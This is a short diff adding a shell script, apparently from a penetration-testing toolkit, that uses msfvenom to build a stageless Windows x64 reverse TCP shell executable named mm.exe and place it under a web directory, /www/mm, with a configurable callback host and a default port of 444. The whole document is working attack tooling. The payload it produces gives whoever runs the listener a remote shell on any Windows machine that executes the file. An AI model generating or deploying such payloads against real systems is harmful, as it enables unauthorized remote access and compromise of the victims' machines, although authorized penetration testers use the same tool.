@@ -1,0 +1,9 @@
+# description: msfvenom Windows x64 stageless reverse TCP shell as exe under /www/mm
+LPORT="${lport:-444}"
+OUTDIR='/www/mm'
+OUTFILE="mm.exe"
+msfvenom -p windows/x64/shell_reverse_tcp \
+  LHOST="${lhost}" \
+  LPORT=${LPORT} \
+  -f exe \
+  -o "${OUTDIR}/${OUTFILE}"
